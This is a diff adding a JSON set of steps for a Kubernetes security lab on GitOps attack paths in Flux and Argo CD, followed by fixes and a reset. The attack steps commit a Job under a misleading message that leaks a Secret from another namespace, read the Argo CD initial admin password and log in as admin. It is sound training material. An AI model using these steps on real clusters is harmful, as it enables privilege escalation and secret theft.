@@ -1,0 +1,104 @@
+[
+  {
+    "title": "Who does Flux deploy as?",
+    "cmd": "kubectl get clusterrolebinding cluster-reconciler -o custom-columns='ROLE:.roleRef.name,SUBJECTS:.subjects[*].name'\nkubectl -n flux-system get deploy kustomize-controller -o jsonpath='{.spec.template.spec.containers[0].args}'; echo",
+    "see": "`cluster-admin` bound to `kustomize-controller,helm-controller`. The args list has no `--default-service-account` and no `--no-cross-namespace-refs`.",
+    "why": "Flux applies Git with its controllers' identity unless a Kustomization or HelmRelease names another one. Without the lockdown flags, nothing forces tenants to name one."
+  },
+  {
+    "title": "Find the tenant's Kustomization and its source",
+    "cmd": "kubectl get kustomizations.kustomize.toolkit.fluxcd.io -A -o custom-columns='NAMESPACE:.metadata.namespace,NAME:.metadata.name,PATH:.spec.path,SERVICEACCOUNT:.spec.serviceAccountName,TARGETNS:.spec.targetNamespace'\nkubectl -n gitops-team get gitrepository team-web -o custom-columns='URL:.spec.url,BRANCH:.spec.ref.branch,AUTH:.spec.secretRef.name,VERIFY:.spec.verify.mode'",
+    "see": "`gitops-team   team-web   ./apps   <none>   <none>` and a GitRepository on `main` with `VERIFY <none>`.",
+    "why": "`SERVICEACCOUNT <none>` is the finding: this tenant's commits are applied as cluster-admin. `VERIFY <none>` means Flux deploys unsigned commits."
+  },
+  {
+    "title": "Open a tunnel to Gitea",
+    "cmd": "kubectl -n platform port-forward --address 127.0.0.1 svc/gitea 3001:3000",
+    "see": "`Forwarding from 127.0.0.1:3001 -> 3000`. Leave it running and use a second terminal for the next steps (export `KUBECONFIG` there too).",
+    "why": "Bound to 127.0.0.1 only, so nothing else on your network can reach the lab's Git server."
+  },
+  {
+    "title": "As gitops-dev: what does Git let you do?",
+    "cmd": "curl -s -u gitops-dev:gitops-dev-pass http://127.0.0.1:3001/api/v1/repos/gitops-fleet/team-web/branches/main | grep -oE '\"(verified|protected|required_approvals|user_can_push)\":[a-z0-9]+'\ncurl -s -o /dev/null -w '%{http_code}\\n' -u gitops-dev:gitops-dev-pass http://127.0.0.1:3001/api/v1/repos/gitops-fleet/platform-addons",
+    "see": "`\"verified\":false`, `\"protected\":false`, `\"required_approvals\":0`, `\"user_can_push\":true`, then `404` for platform-addons.",
+    "why": "gitops-dev can push straight to the branch Flux deploys, with no review and no signature. The 404 shows the account is limited to one repository: that is the access a real developer, or a stolen developer token, has."
+  },
+  {
+    "title": "Clone the repository as gitops-dev",
+    "cmd": "rm -rf /tmp/gitops-team-web\ngit clone -q -c credential.helper= http://gitops-dev:gitops-dev-pass@127.0.0.1:3001/gitops-fleet/team-web.git /tmp/gitops-team-web\ngit -C /tmp/gitops-team-web log --oneline\nfind /tmp/gitops-team-web/apps -type f",
+    "see": "`ba1de61 team-web: initial manifests` and the two files under `apps/web/`.",
+    "why": "No `kustomization.yaml` in `apps/`, so Flux applies every manifest it finds there. Note that the clone URL stores the password in `.git/config`: the clean-up step deletes the folder."
+  },
+  {
+    "title": "Commit a Job into gitops-vault",
+    "cmd": "cat > /tmp/gitops-team-web/apps/web/gitops-proof.yaml <<'EOF'\napiVersion: batch/v1\nkind: Job\nmetadata:\n  name: gitops-proof\n  namespace: gitops-vault\nspec:\n  backoffLimit: 0\n  template:\n    spec:\n      restartPolicy: Never\n      containers:\n        - name: proof\n          image: docker.io/library/alpine:3.23\n          imagePullPolicy: IfNotPresent\n          command: [\"sh\", \"-c\", \"echo \\\"release-signing token: $TOKEN\\\"\"]\n          env:\n            - name: TOKEN\n              valueFrom:\n                secretKeyRef:\n                  name: release-signing\n                  key: token\nEOF\ngit -C /tmp/gitops-team-web add apps/web/gitops-proof.yaml\ngit -C /tmp/gitops-team-web -c user.name=gitops-dev -c user.email=gitops-dev@lab.invalid commit -q -m \"web: add health check job\"\ngit -C /tmp/gitops-team-web push -q origin main && git -C /tmp/gitops-team-web log --oneline -1",
+    "see": "A new commit such as `3db0ec3 web: add health check job`.",
+    "why": "Nothing in the manifest is unusual: a Job, a pinned image, a Secret reference. The only problem is the namespace, and nothing on the Git side checks it."
+  },
+  {
+    "title": "Wait for Flux, then read your Job's output",
+    "cmd": "kubectl -n gitops-vault wait --for=create job/gitops-proof --timeout=180s\nkubectl -n gitops-vault wait --for=condition=complete job/gitops-proof --timeout=120s\nkubectl -n gitops-vault logs job/gitops-proof",
+    "see": "`job.batch/gitops-proof condition met` twice, then `release-signing token: CSL{...}`.",
+    "why": "A Git push became a workload in a namespace the team must not reach, reading a Secret there. Submit the token. A ClusterRoleBinding in the same commit would have made it permanent."
+  },
+  {
+    "title": "Record who applied it (your evidence)",
+    "cmd": "kubectl -n gitops-vault get job gitops-proof -o jsonpath='{.metadata.labels}{\"\\n\"}{.metadata.managedFields[*].manager}{\"\\n\"}'",
+    "see": "`{\"kustomize.toolkit.fluxcd.io/name\":\"team-web\",\"kustomize.toolkit.fluxcd.io/namespace\":\"gitops-team\"}` and `kustomize-controller kube-controller-manager`.",
+    "why": "Your report needs this: the object was created by `kustomize-controller` on behalf of the gitops-team Kustomization, not by you with kubectl. `kube-controller-manager` only appears as a second manager because it writes the Job's completion status."
+  },
+  {
+    "title": "Argo CD: read the default AppProject and its Applications",
+    "cmd": "kubectl -n argocd get appproject default -o jsonpath='{.spec}'; echo\nkubectl -n argocd get applications -o custom-columns='NAME:.metadata.name,PROJECT:.spec.project,PATH:.spec.source.path,DEST_NS:.spec.destination.namespace,SYNC:.status.sync.status,AUTO_PRUNE:.spec.syncPolicy.automated.prune'",
+    "see": "`\"clusterResourceWhitelist\":[{\"group\":\"*\",\"kind\":\"*\"}]`, `\"destinations\":[{\"namespace\":\"*\",\"server\":\"*\"}]`, `\"sourceRepos\":[\"*\"]`, and `gitops-platform-addons` in project `default` with auto-sync and prune.",
+    "why": "The default AppProject allows any repository, any cluster and namespace, and cluster-scoped objects. Every Application left in it is limited only by who can change its repository."
+  },
+  {
+    "title": "Find the initial admin password",
+    "cmd": "kubectl -n argocd get secret argocd-initial-admin-secret -o jsonpath='{.metadata.creationTimestamp}'; echo\nARGO_PASS=$(kubectl -n argocd get secret argocd-initial-admin-secret -o jsonpath='{.data.password}' | base64 -d)\necho \"${#ARGO_PASS} characters\"",
+    "see": "The Secret's creation date (the install day) and `16 characters`.",
+    "why": "The initial admin password is still stored, only base64-encoded, so anyone who can read Secrets in argocd becomes Argo CD admin. Argo CD's docs say to delete it once the password is changed. Don't paste the password into a report."
+  },
+  {
+    "title": "Open a tunnel to the Argo CD API",
+    "cmd": "kubectl -n argocd port-forward --address 127.0.0.1 svc/argocd-server 8080:443",
+    "see": "`Forwarding from 127.0.0.1:8080 -> 8080`. Leave it running in a third terminal, and go back to the terminal where you set `ARGO_PASS`.",
+    "why": "Still 127.0.0.1 only. On a client, check whether argocd-server is also on an Ingress or LoadBalancer."
+  },
+  {
+    "title": "Log in to the Argo CD API as admin",
+    "cmd": "ARGO_TOKEN=$(curl -sk https://127.0.0.1:8080/api/v1/session -H 'Content-Type: application/json' -d \"{\\\"username\\\":\\\"admin\\\",\\\"password\\\":\\\"$ARGO_PASS\\\"}\" | sed -E 's/.*\"token\":\"([^\"]+)\".*/\\1/')\ncurl -sk -H \"Authorization: Bearer $ARGO_TOKEN\" 'https://127.0.0.1:8080/api/v1/account/can-i/clusters/update/*'; echo\ncurl -sk -H \"Authorization: Bearer $ARGO_TOKEN\" https://127.0.0.1:8080/api/v1/repositories | grep -oE '\"(repo|username|password)\":\"[^\"]*\"'",
+    "see": "`{\"value\":\"yes\"}`, then the platform-addons repo URL and `\"username\":\"gitops-bot\"`, with no password field.",
+    "why": "The local admin account works, and with it every project, cluster and repository setting. The API hides repository passwords, which is exactly what the 2025 advisory in the lesson got wrong for project tokens."
+  },
+  {
+    "title": "Point an Application at kube-system under default",
+    "cmd": "kubectl apply -f - <<'EOF'\napiVersion: argoproj.io/v1alpha1\nkind: Application\nmetadata:\n  name: gitops-probe\n  namespace: argocd\n  labels:\n    owner: training\nspec:\n  project: default\n  source:\n    repoURL: http://gitea.platform.svc.cluster.local:3000/gitops-fleet/platform-addons.git\n    targetRevision: main\n    path: addons\n  destination:\n    server: https://kubernetes.default.svc\n    namespace: kube-system\nEOF\nkubectl -n argocd wait application/gitops-probe --for=jsonpath='{.status.sync.status}'=OutOfSync --timeout=90s\nkubectl -n argocd get application gitops-probe -o jsonpath='{.spec.project}{\" -> \"}{.spec.destination.namespace}{\": \"}{.status.sync.status}{\", conditions: \"}{.status.conditions}{\"\\n\"}'",
+    "see": "`application.argoproj.io/gitops-probe created`, then `default -> kube-system: OutOfSync, conditions:` (empty).",
+    "why": "Argo CD accepted an Application aimed at kube-system: OutOfSync with no error means one sync would deploy there. Nothing synced it here, because no sync policy was set."
+  },
+  {
+    "title": "Fix 1: make Flux impersonate the tenant's ServiceAccount",
+    "cmd": "kubectl auth can-i get secrets -n gitops-vault --as=system:serviceaccount:gitops-team:gitops-team-deployer\nkubectl -n gitops-team patch kustomization team-web --type=merge -p '{\"spec\":{\"serviceAccountName\":\"gitops-team-deployer\"}}'\nkubectl -n gitops-team annotate kustomization team-web reconcile.fluxcd.io/requestedAt=\"$(date +%s)\" --overwrite\nkubectl -n gitops-team wait kustomization/team-web --for=jsonpath='{.status.conditions[?(@.type==\"Ready\")].reason}'=ReconciliationFailed --timeout=120s\nkubectl -n gitops-team get kustomization team-web -o jsonpath='{.status.conditions[?(@.type==\"Ready\")].message}'",
+    "see": "`no` from can-i, then `Job/gitops-vault/gitops-proof dry-run failed (Forbidden): ... User \"system:serviceaccount:gitops-team:gitops-team-deployer\" cannot patch resource \"jobs\" ... in the namespace \"gitops-vault\"`.",
+    "why": "The same commit now fails, because Flux impersonates a ServiceAccount that is admin in gitops-team only. Setting `--default-service-account` on the controller makes this the default for every tenant."
+  },
+  {
+    "title": "Fix 2: give the team its own AppProject",
+    "cmd": "kubectl apply -f - <<'EOF'\napiVersion: argoproj.io/v1alpha1\nkind: AppProject\nmetadata:\n  name: gitops-team\n  namespace: argocd\n  labels:\n    owner: training\nspec:\n  description: Platform add-ons. One repo, one namespace, no cluster-scoped objects, no RBAC.\n  sourceRepos:\n    - http://gitea.platform.svc.cluster.local:3000/gitops-fleet/platform-addons.git\n  destinations:\n    - server: https://kubernetes.default.svc\n      namespace: gitops-addons\n  clusterResourceWhitelist: []\n  namespaceResourceBlacklist:\n    - group: rbac.authorization.k8s.io\n      kind: \"*\"\nEOF\nkubectl -n argocd patch application gitops-probe --type=merge -p '{\"spec\":{\"project\":\"gitops-team\"}}'\nkubectl -n argocd annotate application gitops-probe argocd.argoproj.io/refresh=normal --overwrite\nkubectl -n argocd wait application/gitops-probe --for=jsonpath='{.status.conditions[0].type}'=InvalidSpecError --timeout=90s\nkubectl -n argocd get application gitops-probe -o jsonpath='{.status.conditions[0].message}'; echo",
+    "see": "`application destination server 'https://kubernetes.default.svc' and namespace 'kube-system' do not match any of the allowed destinations in project 'gitops-team'`.",
+    "why": "A dedicated AppProject limits the repository, the destination and the resource kinds, and blocks RBAC objects. Then move real Applications out of default and empty the default project."
+  },
+  {
+    "title": "Fix 3: protect main and require signed commits",
+    "cmd": "curl -s -o /dev/null -w '%{http_code}\\n' -u lab-admin:lab-admin-pass -H 'Content-Type: application/json' -X POST http://127.0.0.1:3001/api/v1/repos/gitops-fleet/team-web/branch_protections -d '{\"rule_name\":\"main\",\"enable_push\":false,\"required_approvals\":1,\"require_signed_commits\":true}'\necho \"# test\" >> /tmp/gitops-team-web/README.md\ngit -C /tmp/gitops-team-web -c user.name=gitops-dev -c user.email=gitops-dev@lab.invalid commit -qam \"docs: test push to main\"\ngit -C /tmp/gitops-team-web push origin main 2>&1 | grep -E 'protected|rejected'\ngit -C /tmp/gitops-team-web reset -q --hard HEAD~1",
+    "see": "`201`, then `remote: error: Branch main is protected from unverified commit ...` and `! [remote rejected] main -> main (pre-receive hook declined)`.",
+    "why": "gitops-dev can still propose changes, but a reviewer and a signing key now stand between a push and the cluster. On the cluster side, Flux's `.spec.verify` refuses unsigned commits too."
+  },
+  {
+    "title": "Put the lab back",
+    "cmd": "curl -s -o /dev/null -w '%{http_code}\\n' -u lab-admin:lab-admin-pass -X DELETE http://127.0.0.1:3001/api/v1/repos/gitops-fleet/team-web/branch_protections/main\nkubectl -n gitops-team patch kustomization team-web --type=json -p '[{\"op\":\"remove\",\"path\":\"/spec/serviceAccountName\"}]'\nkubectl -n argocd delete application gitops-probe\nkubectl -n argocd delete appproject gitops-team\ngit -C /tmp/gitops-team-web rm -q apps/web/gitops-proof.yaml\ngit -C /tmp/gitops-team-web -c user.name=gitops-dev -c user.email=gitops-dev@lab.invalid commit -q -m \"web: remove proof job\"\ngit -C /tmp/gitops-team-web push -q origin main\nkubectl -n gitops-vault wait --for=delete job/gitops-proof --timeout=180s\nrm -rf /tmp/gitops-team-web",
+    "see": "`204`, `patched`, both Argo CD objects `deleted`, then `job.batch/gitops-proof condition met` once Flux prunes the Job.",
+    "why": "Undo the fixes so the next learner gets the vulnerable lab. Stop both port-forwards with Ctrl-C. `./setup.sh --scenario k8s-14-gitops-attack-paths-flux-and-argo-cd` also resets everything."
+  }
+]
